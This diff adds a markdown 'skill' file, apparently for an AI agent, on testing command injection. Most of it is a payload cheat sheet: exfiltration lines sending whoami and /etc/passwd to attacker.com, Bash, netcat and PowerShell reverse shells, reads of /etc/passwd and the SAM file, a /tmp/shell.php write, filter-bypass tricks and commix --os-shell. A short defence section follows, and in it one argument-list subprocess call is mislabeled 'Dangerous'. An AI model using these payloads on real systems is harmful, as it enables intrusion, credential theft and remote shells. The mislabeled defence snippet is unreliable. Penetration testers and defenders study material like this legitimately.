@@ -1,0 +1,302 @@
+---
+name: command-injection-testing
+description: Professional skills and methodologies for testing command injection vulnerabilities
+version: 1.0.0
+---
+
+# Command Injection Vulnerability Testing
+
+## Overview
+
+Command injection is a vulnerability that allows an application to execute system commands. When an application passes user input directly to system commands, attackers can execute arbitrary commands. This skill provides methods for detecting, exploiting, and defending against command injection.
+
+## Vulnerability Principle
+
+When an application calls system commands without adequately validating or filtering user input, attackers can inject additional commands.
+
+**Dangerous Code Examples:**
+```php
+// PHP
+system("ping " . $_GET['ip']);
+
+// Python
+os.system("ping " + user_input)
+
+// Node.js
+child_process.exec("ping " + user_input)
+```
+
+## Testing Methods
+
+### 1. Identify Command Execution Points
+
+**Common Functions:**
+- Ping functionality
+- DNS queries
+- File operations
+- System information
+- Log viewing
+- Backup and recovery
+
+### 2. Basic Detection
+
+**Test Command Separators:**
+```
+;  # Command separator (Linux/Windows)
+&  # Background execution (Linux/Windows)
+|  # Pipe symbol (Linux/Windows)
+&& # Logical AND (Linux/Windows)
+|| # Logical OR (Linux/Windows)
+`  # Command substitution (Linux)
+$() # Command substitution (Linux)
+```
+
+**Test Payloads:**
+```
+127.0.0.1; id
+127.0.0.1 && whoami
+127.0.0.1 | cat /etc/passwd
+127.0.0.1 `whoami`
+127.0.0.1 $(whoami)
+```
+
+### 3. Blind Command Injection
+
+**Time Delay Detection:**
+```
+127.0.0.1; sleep 5
+127.0.0.1 && sleep 5
+127.0.0.1 | sleep 5
+```
+
+**Out-of-Band Data Exfiltration:**
+```
+127.0.0.1; curl http://attacker.com/?$(whoami)
+127.0.0.1 && wget http://attacker.com/$(cat /etc/passwd)
+```
+
+**DNS Out-of-Band:**
+```
+127.0.0.1; nslookup $(whoami).attacker.com
+```
+
+## Exploitation Techniques
+
+### Basic Command Execution
+
+**Linux:**
+```
+; id
+; whoami
+; uname -a
+; cat /etc/passwd
+; ls -la
+```
+
+**Windows:**
+```
+& whoami
+& ipconfig
+& type C:\Windows\System32\drivers\etc\hosts
+& dir
+```
+
+### File Operations
+
+**Read Files:**
+```
+; cat /etc/passwd
+; type C:\Windows\System32\config\sam
+; head -n 20 /var/log/apache2/access.log
+```
+
+**Write Files:**
+```
+; echo "<?php phpinfo(); ?>" > /tmp/shell.php
+; echo "test" > C:\temp\test.txt
+```
+
+### Reverse Shell
+
+**Bash:**
+```
+; bash -i >& /dev/tcp/attacker.com/4444 0>&1
+```
+
+**Netcat:**
+```
+; nc -e /bin/bash attacker.com 4444
+; rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc attacker.com 4444 >/tmp/f
+```
+
+**PowerShell:**
+```
+& powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('attacker.com',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
+
+## Bypass Techniques
+
+### Space Bypass
+
+```
+${IFS}id
+${IFS}whoami
+$IFS$9id
+<>
+%09 (Tab)
+%20 (Space)
+```
+
+### Command Separator Bypass
+
+**Encoding Bypass:**
+```
+%3b (;)
+%26 (&)
+%7c (|)
+```
+
+**Newline Bypass:**
+```
+%0a (Newline)
+%0d (Carriage Return)
+```
+
+### Keyword Filter Bypass
+
+**Variable Concatenation:**
+```bash
+a=w;b=ho;c=ami;$a$b$c
+```
+
+**Wildcards:**
+```bash
+/bin/c?t /etc/passwd
+/usr/bin/ca* /etc/passwd
+```
+
+**Quote Bypass:**
+```bash
+w'h'o'a'm'i
+w"h"o"a"m"i
+```
+
+**Backslash:**
+```bash
+w\ho\am\i
+```
+
+**Base64 Encoding:**
+```bash
+echo "d2hvYW1p" | base64 -d | bash
+```
+
+### Length Limit Bypass
+
+**Using Files:**
+```bash
+echo "id" > /tmp/c
+sh /tmp/c
+```
+
+**Using Environment Variables:**
+```bash
+export x='id';$x
+```
+
+## Tool Usage
+
+### Commix
+
+```bash
+# Basic scanning
+python commix.py -u "http://target.com/ping?ip=127.0.0.1"
+
+# Specify injection point
+python commix.py -u "http://target.com/ping?ip=INJECT_HERE" --data="ip=INJECT_HERE"
+
+# Obtain Shell
+python commix.py -u "http://target.com/ping?ip=127.0.0.1" --os-shell
+```
+
+### Burp Suite
+
+1. Intercept requests
+2. Send to Intruder
+3. Use command injection payload lists
+4. Observe responses or time delays
+
+## Verification and Reporting
+
+### Verification Steps
+
+1. Confirm ability to execute system commands
+2. Verify command execution results
+3. Assess impact (system control, data exfiltration, etc.)
+4. Record complete Proof of Concept (POC)
+
+### Reporting Key Points
+
+- Vulnerability location and input parameters
+- Types of executable commands
+- Complete exploitation steps and POC
+- Remediation suggestions (input validation, parameterization, whitelisting, etc.)
+
+## Defense Measures
+
+### Recommended Solutions
+
+1. **Avoid Command Execution**
+   - Use APIs instead of system commands
+   - Use library functions instead of commands
+
+2. **Input Validation**
+   ```python
+   import re
+   
+   def validate_ip(ip):
+       pattern = r'^(\d{1,3}\.){3}\d{1,3}$'
+       if not re.match(pattern, ip):
+           raise ValueError("Invalid IP")
+       parts = ip.split('.')
+       if not all(0 <= int(p) <= 255 for p in parts):
+           raise ValueError("Invalid IP range")
+       return ip
+   ```
+
+3. **Parameterized Commands**
+   ```python
+   import subprocess
+   
+   # Dangerous
+   subprocess.call(['ping', '-c', '1', user_input])
+   
+   # Secure - using argument list
+   subprocess.call(['ping', '-c', '1', validated_ip])
+   ```
+
+4. **Whitelist Validation**
+   ```python
+   ALLOWED_COMMANDS = ['ping', 'nslookup']
+   ALLOWED_OPTIONS = {'ping': ['-c', '-n']}
+   
+   if command not in ALLOWED_COMMANDS:
+       raise ValueError("Command not allowed")
+   ```
+
+5. **Least Privilege**
+   - Run applications using low-privilege users
+   - Restrict filesystem access
+   - Use chroot or container isolation
+
+6. **Output Filtering**
+   - Limit output content
+   - Filter sensitive information
+   - Log command execution
+
+## Precautions
+
+- Conduct testing only in authorized environments
+- Avoid causing damage to systems
+- Note differences in commands across operating systems
+- Consider the scope of impact during command execution testing
